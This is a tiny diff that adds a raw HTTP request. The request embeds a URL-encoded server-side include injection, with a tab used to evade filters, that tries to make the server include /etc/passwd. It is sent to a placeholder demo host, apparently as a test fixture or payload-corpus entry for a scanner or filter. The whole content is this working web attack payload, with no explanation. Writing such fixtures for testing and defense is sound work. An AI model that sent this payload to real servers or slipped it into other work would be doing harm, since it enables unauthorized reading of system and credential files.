@@ -1,0 +1,4 @@
+GET /a?file=<!--%23include%09virtual%3D"/etc/passwd"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
